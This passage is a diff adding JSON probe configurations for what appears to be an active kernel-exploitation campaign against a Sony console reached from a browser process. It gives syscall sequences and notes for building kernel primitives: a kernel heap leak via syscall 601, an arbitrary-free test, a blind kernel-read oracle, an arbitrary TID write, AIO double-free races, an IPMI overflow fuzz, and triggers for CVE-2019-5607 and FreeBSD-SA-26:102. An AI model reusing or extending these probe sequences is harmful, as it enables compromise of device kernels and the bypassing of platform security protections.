+       0,
+       0
+      ]
+     },
+     {
+      "group": "s718",
+      "sys": 718,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s719",
+      "sys": 719,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s720",
+      "sys": 720,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s721",
+      "sys": 721,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s722",
+      "sys": 722,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s723",
+      "sys": 723,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s724",
+      "sys": 724,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s725",
+      "sys": 725,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s726",
+      "sys": 726,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s727",
+      "sys": 727,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s728",
+      "sys": 728,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s729",
+      "sys": 729,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s730",
+      "sys": 730,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s731",
+      "sys": 731,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s732",
+      "sys": 732,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s733",
+      "sys": 733,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s734",
+      "sys": 734,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect slice 716-734 of the Sony sysent survey (P35 hung somewhere in 677-734). Zero args, every return dumped per group. A hang narrows the blocking syscall to this slice; a return gives the full return table for it."
+  },
+  {
+   "name": "P52_sony_716_724",
+   "rank": 190,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s716",
+      "sys": 716,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s717",
+      "sys": 717,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s718",
+      "sys": 718,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s719",
+      "sys": 719,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s720",
+      "sys": 720,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s721",
+      "sys": 721,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s722",
+      "sys": 722,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s723",
+      "sys": 723,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s724",
+      "sys": 724,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect of the Sony 716-734 range, which PANICKED the kernel with zero args (P38, console DOWN). Range 716-724. A panic here is a real unchecked-dereference bug; after narrowing to one number, the next step is to pass a valid user buffer and then a kernel address in the dereferenced argument slot."
+  },
+  {
+   "name": "P53_sony_725_734",
+   "rank": 189,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s725",
+      "sys": 725,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s726",
+      "sys": 726,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s727",
+      "sys": 727,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s728",
+      "sys": 728,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s729",
+      "sys": 729,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s730",
+      "sys": 730,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s731",
+      "sys": 731,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s732",
+      "sys": 732,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s733",
+      "sys": 733,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s734",
+      "sys": 734,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect of the Sony 716-734 range, which PANICKED the kernel with zero args (P38, console DOWN). Range 725-734. A panic here is a real unchecked-dereference bug; after narrowing to one number, the next step is to pass a valid user buffer and then a kernel address in the dereferenced argument slot."
+  },
+  {
+   "name": "P55_sony_730_734",
+   "rank": 188,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s730",
+      "sys": 730,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s731",
+      "sys": 731,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s732",
+      "sys": 732,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s733",
+      "sys": 733,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s734",
+      "sys": 734,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect of Sony 730-734 after P53 (725-734) PANICKED the kernel with zero args."
+  },
+  {
+   "name": "P57_sony_733_734",
+   "rank": 186,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s733",
+      "sys": 733,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s734",
+      "sys": 734,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect of Sony 733-734: P55 (730-734) crashed the kernel with zero args."
+  },
+  {
+   "name": "P58_trace734_buf",
+   "rank": 191,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "tr0",
+      "sys": 734,
+      "args": [
+       0,
+       "@bufx:tr0:64",
+       256,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "tr1",
+      "sys": 734,
+      "args": [
+       1,
+       "@bufx:tr1:64",
+       256,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "trace_ctrl(734) with a VALID output buffer instead of NULL: the all-zero call panicked the kernel, and the corpus shape is trace_ctrl(cmd, outbuf, size). If it returns, the dumped 0xAA buffers show whether the kernel wrote trace data (kernel read)."
+  },
+  {
+   "name": "P59_trace734_allbuf",
+   "rank": 192,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "allbuf",
+      "sys": 734,
+      "args": [
+       "@bufx:t1:64",
+       "@bufx:t2:64",
+       256,
+       "@bufx:t3:64",
+       "@bufx:t4:64",
+       0
+      ]
+     }
+    ]
+   },
+   "note": "trace_ctrl(734) with a valid buffer in every pointer-capable slot (arg1, arg2, arg4, arg5; arg3=0x100). The all-zero call and the cmd0+valid-arg2 call both panicked the kernel, so at least one other argument is dereferenced. If this returns, the dumped 0xAA buffers show which slot the kernel wrote; then narrow one slot at a time."
+  },
+  {
+   "name": "P61_mdbg_leak_601",
+   "rank": 210,
+   "probe": "mdbg_leak_601",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "KERNEL HEAP READ: mdbg_service(601) cmd 0x10 does malloc(0x1000) then copyout to arg1 BEFORE zeroing or freeing, with no credential check (recovered asm 0xca0d6c). We pass a 0x1000 stage buffer and dump the first 0x400 bytes in 16 chunks (l0..l15). Any non-0xAA qword is leaked kernel memory - likely heap pointers."
+  },
+  {
+   "name": "P62_mdbg_init_leak",
+   "rank": 209,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "q0",
+      "sys": 601,
+      "args": [
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "init1",
+      "sys": 601,
+      "args": [
+       1,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "leak10",
+      "sys": 601,
+      "args": [
+       16,
+       "@bufx:k10:64",
+       0
+      ]
+     },
+     {
+      "group": "leak05",
+      "sys": 601,
+      "args": [
+       5,
+       "@bufx:k05:64",
+       0
+      ]
+     }
+    ]
+   },
+   "note": "mdbg session ordering hypothesis: 601 cmd 0x10 returned -1 standalone, but the mdbg service may need cmd 0x00 (state query+lock) and 0x01 (process init) first. Sequence: 601(0), 601(1), 601(0x10, buf), 601(5, buf). Dumps k10/k05: any non-0xAA byte is leaked kernel memory. Returns are in POC_T slots."
+  },
+  {
+   "name": "P63_mdbg_free_test",
+   "rank": 211,
+   "probe": "mdbg_free_test",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "ptr": "0x4141414141414141",
+    "ptr2": "0x4242424242424242"
+   },
+   "note": "Arbitrary-free proof: 601 cmd 0x12 plants two invalid qwords at td+0x578/0x580, then exit(0) runs teardown. A kernel panic proves the free primitive executed; a clean exit means the command was gated or teardown did not run."
+  },
+  {
+   "name": "P64_aio_two_kids",
+   "rank": 162,
+   "probe": "thr_new_aio_doublefree",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "two_kids"
+   },
+   "note": "Reclaim build step 1: two barrier-synced thr_new children both call 662(IDBUF,1) on the same AIO id0 at the same moment, while the parent stays free and dumps. Both children returning 0 means the rem_ids==2 double-free path was hit; a panic is also positive. Unlike P50, the racing deletes are two peers and the parent never blocks."
+  },
+  {
+   "name": "P65_trace_ctx",
+   "rank": 193,
+   "probe": "mdbg_trace_ctx",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Aim test for the trace_ctrl(734) NULL deref: 601 cmd 0x11 installs our 0x480 buffer at td+0x578, then 734 runs in the same chain (the SIGSTOP from 0x11 only lands on return to userland). Console DOWN = 734 ignored the context; console UP without a dump = 734 consumed our buffer."
+  },
+  {
+   "name": "P66_trace_ctx12",
+   "rank": 194,
+   "probe": "mdbg_trace_ctx12",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Aim trace_ctrl(734) through td+0x578 set by 601 cmd 0x12 (which returns normally, unlike 0x11). If 734 reads that field, the NULL panic disappears and the pivot returns a dump; the fake 0x480 context is fully controlled stage data."
+  },
+  {
+   "name": "P67_aio_triple",
+   "rank": 163,
+   "probe": "thr_new_aio_doublefree",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "triple"
+   },
+   "note": "Three concurrent AIO deletes on THREE DIFFERENT ids of the same count=3 group. Per-request state locks differ, so the threads do not serialize; they all race the shared rem_ids accounting and the group lifetime. Dump: idbuf (3 ids), mk0..mk2 (delete returns), resc. Two 0s or a panic would mean the group was torn down twice."
+  },
+  {
+   "name": "P68_tid_raw",
+   "rank": 148,
+   "probe": "thr_new_child",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "park": 4,
+    "kids": 1,
+    "ctid": "0x123400000000"
+   },
+   "note": "Raw-store test for the kernel TID write: thr_new child_tid is aimed at an UNMAPPED user address (0x123400000000). If the kernel uses copyout/suword the fault is caught (console UP, ret -1). If it uses a raw store the kernel faults and PANICS - which proves an arbitrary kernel write of the TID at an attacker-chosen address. No KASLR needed for this discrimination."
+  },
+  {
+   "name": "P69_mdbg_cmd0d",
+   "rank": 149,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "cmd0d",
+      "sys": 601,
+      "args": [
+       13,
+       "@bufx:t0d:64",
+       0
+      ]
+     },
+     {
+      "group": "cmd13",
+      "sys": 601,
+      "args": [
+       19,
+       "@bufx:t13:64",
+       0
+      ]
+     }
+    ]
+   },
+   "note": "mdbg commands 0x0d (thread enumeration via linked list) and 0x13 (device state read) with valid buffers - the only map-documented commands we never called live. Buffers are 0xAA-filled and dumped; any kernel-written byte is new."
+  },
+  {
+   "name": "P70_oracle597",
+   "rank": 196,
+   "probe": "oracle597",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Blind kernel-read oracle: two child threads each run 601(cmd 0x12) to set their own td+0x578 to a fake context, then call 597, which reads *(u32*)(ctx+0x128) and branches. Fake contexts hold 0 vs 0x2000000 at +0x128. Different return codes (mk1 != mk2) prove the kernel-memory comparison is observable, i.e. a 1-bit read of an arbitrary address (set +0x578 = addr-0x128)."
+  },
+  {
+   "name": "P71_ipmi_lengths",
+   "rank": 151,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "c_base",
+      "sys": 622,
+      "args": [
+       2,
+       "@str:nm:64:aggr_ipmi",
+       64,
+       "@buf:cid:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "c_big",
+      "sys": 622,
+      "args": [
+       2,
+       "@bufx:big:4096",
+       4096,
+       "@buf:cid1:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "open_base",
+      "sys": 622,
+      "args": [
+       1024,
+       "@ref:cid",
+       64,
+       "@buf:c1:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "open_big",
+      "sys": 622,
+      "args": [
+       1024,
+       "@bufx:big2:4096",
+       4096,
+       "@buf:c2:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "disc_base",
+      "sys": 622,
+      "args": [
+       1312,
+       "@ref:cid",
+       64,
+       "@buf:c3:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "disc_big",
+      "sys": 622,
+      "args": [
+       1312,
+       "@bufx:big3:4096",
+       4096,
+       "@buf:c4:64",
+       64,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Length-mismatch fuzz on IPMI 622: each command is called with its normal 64-byte block and then with a 4096-byte 0xAA-filled block. If a handler trusts in_size and copies into a fixed kernel allocation, this is a kernel heap overflow of our data (write primitive). A panic is a positive signal."
+  },
+  {
+   "name": "P72_tcp_loopback",
+   "rank": 197,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Reachability for FreeBSD-SA-26:102 (listen/shutdown TCP race, fixed 2026-12-02, AFTER our Sep-9-2026 kernel): socket(5), bind 127.0.0.1:0x8421, listen, socket(6), connect, accept, shutdown(6), listen(6). All returns dumped. connect=0 => loopback TCP works and the race shape is buildable."
+  },
+  {
+   "name": "P73_tcp_setup",
+   "rank": 198,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "stage": "setup"
+   },
+   "note": "TCP loopback setup only: socket(5), fcntl NONBLOCK, bind 127.0.0.1:0x8421, listen(5), socket(6), fcntl, connect(6). All returns dumped. If this returns and the full variant wedges, the hang is in shutdown/listen - the SA-26:102 shape."
+  },
+  {
+   "name": "P74_tcp_listen_only",
+   "rank": 199,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 4
+   },
+   "note": "TCP bisect: only socket(5), fcntl NONBLOCK, bind 127.0.0.1:0x8421, listen(5). Returns are dumped. A hang here means bind/listen (or fd assumptions) are the blocker, not connect."
+  },
+  {
+   "name": "P75_tcp_connect",
+   "rank": 200,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 7
+   },
+   "note": "TCP bisect through connect: socket(5), fcntl, bind, listen, socket(6), fcntl, connect(6) to our own 127.0.0.1 listener. P74 proved the first four return (socket=5, bind=0, listen=0). A hang here pins it on the second socket/fcntl/connect; a return gives the connect result."
+  },
+  {
+   "name": "P76_tcp_shutdown_only",
+   "rank": 201,
+   "probe": "tcp_loopback",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 8
+   },
+   "note": "Confirmation after the full 9-call sequence PANICKED: 8 calls = socket(5), fcntl, bind, listen, socket(6), fcntl, connect(fails), shutdown(6,2). If this returns and 9 panics, the panic is exactly listen-after-shutdown on a disconnected socket (FreeBSD-SA-26:102 shape, reachable from WebContent)."
+  },
+  {
+   "name": "P77_tcp_accept",
+   "rank": 202,
+   "probe": "tcp_accept",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Connected TCP socket without connect(): bind 0.0.0.0:0x8421, listen, accept (the host PC connects in), then shutdown(6)+listen(6). Accepted fd is deterministic (6) because only fd 5 is open. Requires the host-side connector to be running."
+  },
+  {
+   "name": "P79_tcp_accepted_shutdown",
+   "rank": 204,
+   "probe": "tcp_accept",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 6
+   },
+   "note": "Connected-socket bisect: 6 calls of socket/bind 0.0.0.0/listen/accept/shutdown/listen. The host connector must be running. A return dumps every fd and return value."
+  },
+  {
+   "name": "P80_tcp_accept_p2",
+   "rank": 205,
+   "probe": "tcp_accept",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 5,
+    "port": 33826
+   },
+   "note": "Accept-only retry on a FRESH port (33826): a wedged earlier page may still hold 33825. Host connector must target 33826. Dump shows all returns through accept."
+  },
+  {
+   "name": "P81_tcp_listen_shutdown_race",
+   "rank": 206,
+   "probe": "tcp_accept",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 4,
+    "port": 33827,
+    "stage": "race"
+   },
+   "note": "Blind SA-26:102 race: bind 0.0.0.0:33827, listen, accept the PC connection (connector must target 33827), thr_new child loops listen(6) while the parent shutdown(6). Console panic = buffer reuse under race (positive). Wedge = move on."
+  },
+  {
+   "name": "P82_recorder",
+   "rank": 207,
+   "probe": "recorder",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33828
+   },
+   "note": "Recorder channel: main chain binds 0.0.0.0:33828 and listens; a thr_new child accepts the PC connection and loops write(fd, RECORDER, 8); the parent parks 3s. PC-side reader connects to 33828 and prints what it receives. Receiving RECORDER proves child accept+write work and gives a wedge-proof observation channel."
+  },
+  {
+   "name": "P83_scm_rights",
+   "rank": 152,
+   "probe": "scm_rights",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "SCM_RIGHTS prerequisite for CVE-2019-5607 (f_count leak -> UAF; vulnerable pattern binary-verified on 14.10 per the recovered 14.00 research). socketpair -> 5,6; sendmsg carries fd 1 as SCM_RIGHTS; recvmsg on the peer. Dump: sv fds, received cmsg, received byte. Received fd present => fd passing works and the leak trigger is the next build. Errors => the sandbox filters cmsgs and the lead dies."
+  },
+  {
+   "name": "P84_scm_leak",
+   "rank": 153,
+   "probe": "scm_rights",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "mode": "leak"
+   },
+   "note": "CVE-2019-5607 positive test: TCP socket fd5 bound to 127.0.0.1:0x8431; socketpair; sendmsg with valid SCM_RIGHTS(fd5) plus a malformed second cmsg; close(5); socket(); bind same addr. Second bind -1 (EADDRINUSE) = reference leaked => the UAF primitive is real. 0 = not leaked."
+  },
+  {
+   "name": "P85_scm_leak_ordered",
+   "rank": 154,
+   "probe": "scm_rights",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "mode": "leak"
+   },
+   "note": "Corrected CVE-2019-5607 leak test with measured fd order: socketpair first -> 5,8; TCP socket -> 9; bind(9,127.0.0.1:0x8431); sendmsg(5, SCM_RIGHTS[9] + malformed cmsg); close(9); socket -> 9; bind(9) again. -1 (EADDRINUSE) = leaked reference => UAF primitive real. 0 = not leaked."
+  },
+  {
+   "name": "P86_scm_leak_validbad",
+   "rank": 155,
+   "probe": "scm_rights",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "mode": "leak2"
+   },
+   "note": "Source-guided CVE-2019-5607 trigger: one SCM_RIGHTS cmsg carrying [fd9 (valid), 0x40000000 (invalid)]. The modern fixed code validates all fds before acquiring any reference; the old 11.0-based code acquired while walking, so the invalid second fd aborts after fhold(9) and old error paths leak it. Final bind -1 (EADDRINUSE) = leaked."
+  },
+  {
+   "name": "P78_tcp_accept_only",
+   "rank": 203,
+   "probe": "tcp_accept",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 40,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": 5
+   },
+   "note": "Connected-socket bisect: 5 calls of socket/bind 0.0.0.0/listen/accept/shutdown/listen. The host connector must be running. A return dumps every fd and return value."
+  },
+  {
+   "name": "P56_sony_730_732",
+   "rank": 187,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s730",
+      "sys": 730,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s731",
+      "sys": 731,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s732",
+      "sys": 732,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect of Sony 730-732: P55 (730-734) crashed the kernel with zero args."
+  },
+  {
+   "name": "P54_sony_725_729",
+   "rank": 189,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 30,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "s725",
+      "sys": 725,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s726",
+      "sys": 726,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s727",
+      "sys": 727,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s728",
+      "sys": 728,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "s729",
+      "sys": 729,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Bisect of Sony 725-729 after P53 (725-734) PANICKED the kernel with zero args."
+  },
+  {
+   "name": "P00_kaslr_control",
+   "rank": 12,
+   "probe": "noop",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "KASLR only. Baseline for pivot hang vs. probe hang. Also re-confirms kbase each boot. Ranked low so probes lead, but it still runs each round and anchors attribution.",
+   "spec": {
+    "count": 0
+   }
+  },
+  {
+   "name": "P87_tcp_loop_reach",
+   "rank": 156,
+   "probe": "tcp_loop_reach",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Loopback TCP reachability gate for CVE-2026-127748 (sendfile + MSG_OOB page-cache write). Non-blocking listener: socket->5, fcntl(O_NONBLOCK), bind 127.0.0.1:0x8425, listen, socket->6, connect(6), accept(5) non-blocking. i=5 connect 0 and i=6 accept>=0 means the console can build a local connected TCP pair needed by the sf_buf/OOB shape. connect -1 => sandbox blocks it and the sendfile/OOB lane dies here. No hang possible (accept cannot block)."
+  },
+  {
+   "name": "P88_fs_survey",
+   "rank": 157,
+   "probe": "fs_survey",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
